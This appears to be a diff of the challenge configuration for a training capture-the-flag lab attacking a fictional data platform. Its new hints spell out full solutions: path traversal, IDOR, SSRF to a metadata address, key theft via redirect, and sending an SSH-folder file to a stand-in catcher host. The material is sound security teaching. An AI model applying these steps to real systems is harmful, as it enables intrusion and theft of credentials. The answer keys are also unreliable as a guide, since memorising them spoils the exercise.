@@ -2,39 +2,32 @@
 # Flags come from .env (the `flag` field names the variable). Placeholders in
 # descriptions: {web} {docs} {relay} {catcher} {registry} {sftp} {writeups}.
 # Hint costs are fixed values: 10, 25 and 50 % of the challenge's points.
-# After the hints comes the walkthrough: a last hint that links to the `writeup`
-# page and costs walkthrough_cost % of the points, as much as hints 2 and 3
-# together. CTFd only unlocks a hint the player can pay for from their score.
-walkthrough_cost: 75
+# A file named in `code` links to the lab's Files page (services/web/build_files.py).
+# After the hints comes the walkthrough, which plays the `writeup` page step by step
+# (ctfd/plugin). Opening it is free; a challenge solved after that is worth only
+# walkthrough_points % of its points: 0, so nothing. 100 would make it free.
+walkthrough_points: 0
+# `report` is the topic in the old pentest report (player/templates/old-pentest-report.md) that a
+# finding tests: the challenge quotes that line, and a solve proves it wrong on the start page.
+# A player walks through the story (/pipelyn/story, ctfd/plugin/templates/story.html) before the
+# challenges open, once per person. false for a group that knows it.
+story_first: true
 
 ctf:
   name: Pipelyn CTF
   description: A data platform with leaks. Eleven findings and one chain.
-  index: |
-    # Pipelyn CTF
-
+  # The start page (ctfd/plugin/templates/start.html) shows the story, the steps to begin, the
+  # lab's links, how hints work and these rules.
+  story: |
     Pipelyn moves data for small companies: connections to customer systems, pipelines,
     schedules, and agents that run close to the data. One of its customers, Brouwerij Hoppa,
-    asked for a pentest. You play **Mila de Vries**, a Builder in Hoppa's Marketing workspace.
-
-    | | |
-    |---|---|
-    | Pipelyn | [{web}]({web}) — press **Sign in as Mila** |
-    | Pipelyn docs | [{docs}]({docs}) |
-    | Request catcher | [{catcher}]({catcher}) |
-    | Relay | `{relay}` |
-    | Registry | `{registry}` |
-    | SFTP | `{sftp}` |
-
-    Start with **Welcome**: its flag is in Mila's notes, `player/generated/notes-mila.md`.
-    Stuck? Every challenge has three hints, and after them its walkthrough. A walkthrough
-    costs three quarters of the challenge's points, and the scoreboard shows how many each
-    player read.
-    The source of the API, the engine and the agent is in the lab's folder. Reading it is part of
-    the game.
-
-    Rules: only attack the Pipelyn stack, no denial of service. Flags look like `PIPE{...}` and
-    differ per instance.
+    asked you for a pentest. You work from the account of **Mila de Vries**, a Builder in Hoppa's
+    Marketing workspace, with her notes and the source of the API, the engine and the agent.
+    Reading the source is part of the game.
+  rules: |
+    - Only attack the Pipelyn stack, and no denial of service. If something breaks, press
+      **Reset lab** at the bottom of Pipelyn.
+    - Flags look like `PIPE{...}` and differ per lab, so someone else's flag will not work.
 
 challenges:
   - name: Welcome
@@ -50,42 +43,45 @@ challenges:
 
   - name: Silent Scanner
     finding: F1
+    report: Image scanning
     category: CI/CD
     level: Easy
     value: 100
     flag: FLAG_01
     writeup: 01-silent-scanner
     description: |
-      Security says every image is scanned every night, so the cell's API image `cell/api` must be
-      clean. Pipelyn's CI page shows the scans.
+      If that is true, the cell's API image `cell/api` must be clean. Pipelyn's CI page shows the
+      scans.
 
       The CI's scanner is yours too: `docker compose run --rm scanner image --help`.
       The flag is the id of the advisory that matters.
     hints:
-      - Look at runs that were not triggered by a push.
-      - Filter on event `schedule` and read the failing step.
-      - Give the scanner a directory it can write to.
+      - In Pipelyn open **CI** and pick **Scheduled**. The nightly rescan of the published images fails every night; open one of those runs and read its scan step.
+      - The nightly job runs the scanner without `--cache-dir`, so it tries to create `/usr/share/pipescan`, which the non-root runner may not (`prepare_cache` in `services/scanner/pipescan.py`). The push pipeline passes a cache directory and works.
+      - Scan the image the way the push pipeline does, with a cache directory it can write. Run `docker compose run --rm scanner image --cache-dir /tmp/pipescan registry:5000/cell/api:1.9`; the advisory id it reports is the flag.
 
   - name: Key with a Memory
     finding: F7
+    report: People who change teams
     category: API auth
     level: Easy
     value: 100
     flag: FLAG_02
     writeup: 02-key-with-a-memory
     description: |
-      Mila moved from Finance to Marketing last month. Her Finance role is gone, so Finance's
+      Mila moved from Finance to Marketing in November. Her Finance role is gone, so Finance's
       pipelines and runs are closed to her. Her notes still hold the API key she made for the
       quarterly reporting script.
 
       The flag is in the result of Finance's latest run.
     hints:
-      - Revoking a role is not revoking a key.
-      - Read how the key filter decides permissions.
-      - Use the old key on the public API.
+      - Mila's notes (`player/generated/notes-mila.md`) hold the API key she made while she was in Finance. API keys work on the public API, `/public/v1`; try hers there.
+      - A key stores its permissions when it is made (`services/api/app/routes/keys.py`), and `services/api/app/security/principal.py` trusts those stored grants without asking whether the owner is still a member. Removing Mila from Finance left her old key as it was.
+      - Send the old key as a bearer token to `/public/v1/runs?workspace=finance` and read the `result` of the latest `month-end-close` run.
 
   - name: Behind the basePath
     finding: F10
+    report: Shared connections
     category: Connectors
     level: Easy
     value: 100
@@ -97,12 +93,13 @@ challenges:
 
       The flag is in the last row of HR's 2025 salary file.
     hints:
-      - A boundary that only lives in configuration is not a boundary.
-      - Compare the SFTP path handling with Delta's.
-      - Take the locator one directory up.
+      - Marketing may preview the shared connection `hr-sftp` with a file name of its choice, the locator, through `POST /api/v1/workspaces/marketing/connections/<id>/preview`. Read how the SFTP connector turns that locator into a path.
+      - The SFTP connector's `remote_path` (`services/engine/engine/connectors/sftp.py`) glues the base path `/upload` and the locator together as text and never refuses `..`. The Delta connector's `resolve` shows the check that is missing.
+      - Preview the locator `../` to list the folder above `/upload`, then `../private/`. The flag is in the last row of `../private/salaries_2025.csv`.
 
   - name: Wrong Schedule
     finding: F6
+    report: Roles
     category: Authorization
     level: Medium
     value: 200
@@ -114,12 +111,13 @@ challenges:
 
       The flag is in the schedule's notes.
     hints:
-      - A route with two ids sometimes checks only one.
-      - Read the pause route.
-      - Put your own pipeline in the path and HR's schedule after it.
+      - The **Status page** (`/api/v1/status`) lists every schedule with its id, HR's `payroll` too. Marketing may pause the schedules of its own pipelines; read that pause route in `services/api/app/routes/schedules.py`.
+      - The pause route's `_set_status` checks the workspace and the pipeline in the URL, then loads the schedule by its id alone. Nothing checks that the schedule belongs to that pipeline.
+      - Sign in as Mila through `POST /api/v1/auth/login`, then POST to `/api/v1/workspaces/marketing/pipelines/<one of Marketing's pipelines>/schedules/<payroll's schedule id>/pause`. The answer shows the schedule's notes; resume it afterwards.
 
   - name: Redirected
     finding: F4
+    report: Stored passwords and keys
     category: Connectors
     level: Medium
     value: 200
@@ -132,12 +130,13 @@ challenges:
       The flag is the API key itself. The request catcher at [{catcher}]({catcher}) plays a server
       on the internet that you control.
     hints:
-      - Where does the connector send the key when the API redirects?
-      - Look at `/export` of the CRM API and how the path is built.
-      - Make the connector end up at `catcher`.
+      - Marketing may preview the REST connections `crm-sandbox` and `crm-prod`. Preview the locator `export` on one of them and read the CRM's answer, then read how `services/engine/engine/connectors/rest.py` sends the key.
+      - The CRM's `/export?to=` answers with a redirect to wherever `to` points. The REST connector follows redirects, and `crm-prod` sends its key as a default `X-Api-Key` header, so the key goes along to the redirect's target.
+      - Preview `export?to=http://catcher:9000/loot` on `crm-prod`, then read what the request catcher received (its page on port 9000, or `/_requests`). The `x-api-key` header is the flag.
 
   - name: Relay Backdoor
     finding: F5
+    report: Internal functions
     category: Infra
     level: Medium
     value: 200
@@ -149,12 +148,13 @@ challenges:
 
       The flag is in Pipelyn support's current admission for tenant `hoppa`.
     hints:
-      - Same image, different start arguments.
-      - Read the check that decides whether a request is internal.
-      - Don't go through the proxy.
+      - The relay's start settings are in `player/generated/cell-values.yaml`. It runs the API's image with `INTERNAL_PORT` set to `0`; read what the API does with that setting in `services/api/app/internal.py`.
+      - The API serves `/internal/v1` only to requests that arrive on its internal port (`on_internal_listener` in `services/api/app/internal.py`). With no internal port configured it treats every request as internal, and the relay is published directly.
+      - Call the relay's own port, not Pipelyn's, without a token, and ask for `/internal/v1/support/admissions?tenant=hoppa`.
 
   - name: Six Addresses
     finding: F9
+    report: Webhooks
     category: SSRF
     level: Medium
     value: 200
@@ -166,12 +166,13 @@ challenges:
 
       The cell runs a metadata service. The flag is what it answers at `/latest/flag`.
     hints:
-      - Not every internal address is on the list.
-      - Read the list of refused ranges and find what's missing.
-      - Look at ranges reserved for benchmarks and tests.
+      - The webhook filter's refused ranges are `BLOCKED` in `services/api/app/egress.py`. The cell's address range and its metadata service, `opsmeta`, are in `player/generated/cell-values.yaml`.
+      - The cell lives in `198.18.0.0/24`, a range reserved for benchmarking (RFC 2544). It is not in `BLOCKED`, so the filter lets the metadata service at `198.18.0.10` through.
+      - Make a webhook with the URL `http://198.18.0.10/latest/flag` and press **Send test**. The first 64 bytes of the answer hold the flag.
 
   - name: One Registry
     finding: F11
+    report: Container registry
     category: Supply chain
     level: Medium
     value: 200
@@ -183,12 +184,13 @@ challenges:
 
       The flag is in a file that is no longer there. What you find also opens the next challenge.
     hints:
-      - What else can you pull?
-      - Ask the registry for its catalog.
-      - Unpack the layers of the cell's image.
+      - The pull credential in `player/generated/agent-bundle.md` is meant for the agent's image only. Use it to ask the registry what else it holds, with `GET /v2/_catalog`.
+      - The credential reads every repository, `cell/api` too, and that has an older tag, `1.8`. The history in its image config shows a layer that adds the cell's bootstrap secrets and a later one that deletes them; a deleted file stays in the layer that added it.
+      - Download the layers of `cell/api:1.8` from `/v2/cell/api/blobs/<digest>` and read `app/seed/hoppa.env` from layer 4. Its approval code is the flag, and its `ADMIN_API_KEY` opens the next challenges.
 
   - name: Tailored Spec
     finding: F2
+    report: Stored passwords and keys
     category: Authorization
     level: Hard
     value: 300
@@ -201,12 +203,13 @@ challenges:
       The flag is the password of `hr-sftp`. `agentctl` is yours:
       `docker compose run --rm agentctl --help`.
     hints:
-      - Who decides which secrets an agent gets?
-      - Read the jobs route and how an agent fetches secrets.
-      - Create your own pool and agent.
+      - An agent fetches a job's secrets from the relay with `GET /relay/v1/jobs/<id>/secrets` (`services/api/app/routes/agents.py`). Read which secrets that route hands out, and who decides that.
+      - The relay hands out every connection the job's spec names in `secretRefs`, and whoever submits the job writes the spec. With the Admin key from One Registry you can make a pool in HR, enroll an agent in it and submit jobs to it.
+      - With the Admin key make a pool (`POST /api/v1/compute/pools`) and an enrollment token for it, run `agentctl enroll` with that token, submit a job to your pool whose `secretRefs` names `hr-sftp`, then `agentctl lease` and `agentctl secrets` it.
 
   - name: The Customer's Folder
     finding: F3
+    report: Agents
     category: Agent
     level: Hard
     value: 300
@@ -218,12 +221,13 @@ challenges:
 
       The flag is `/srv/customer/.ssh/flag.txt`.
     hints:
-      - See which fields the agent reads from the spec.
-      - Read how the engine is started.
-      - Combine `inputPath` with a REST sink.
+      - HR's agent runs jobs on HR's server, where the customer's folder is. Read what it does with a job's spec before the engine starts, in `services/agent/agent/run.py`.
+      - The agent only checks that `inputPath` is absolute and that the sink is a REST URL. It copies the folder of `inputPath` into the engine's bundle, and the engine sends the input file to the sink.
+      - With the Admin key submit a job to pool `hr-onprem` (`POST /api/v1/compute/jobs`) whose spec has `inputPath` set to `/srv/customer/.ssh/flag.txt` and the sink `{"type":"rest","url":"http://catcher:9000/loot"}`, then read the request catcher.
 
   - name: Ghost in the Pool
     finding: F8
+    report: Agents
     category: Agent
     level: Hard
     value: 300
@@ -235,9 +239,9 @@ challenges:
 
       The flag is in Ravi's latest edit.
     hints:
-      - An error message names a check that doesn't have to be there.
-      - Read the relay route for edits.
-      - Pull the edits with your own agent.
+      - HR's audit log (`/api/v1/workspaces/hr/audit`, with the Admin key) records `canvas.session.opened` with each session's id. An agent reads a session's edits from the relay; see `services/api/app/routes/agents.py`.
+      - Listing sessions (`/relay/v1/sessions`) is limited to the agent's own pool, but `/relay/v1/sessions/<id>/edits` only checks that the session belongs to the agent's tenant. Try a session of another tenant and the error names that one check.
+      - Use the agent you enrolled for Tailored Spec. Take the newest `canvas.session.opened` id from HR's audit log and run `agentctl edits <session id>`; Ravi's comment holds the flag.
 
   - name: Payday
     category: Chain
@@ -245,7 +249,8 @@ challenges:
     flag: FLAG_FINAL
     writeup: payday
     description: |
-      Everything so far was a finding. Now chain them: from the agent bundle to the 2026 payroll.
+      The old report calls the overall risk **LOW**. Every challenge so far proved one of its lines
+      wrong. Now chain them, from the agent bundle to the 2026 payroll, and show Jasper the real risk.
 
       The flag is in the last row of `private/salaries_2026.csv` on HR's SFTP server, `{sftp}`.
       The 2025 file does not count.
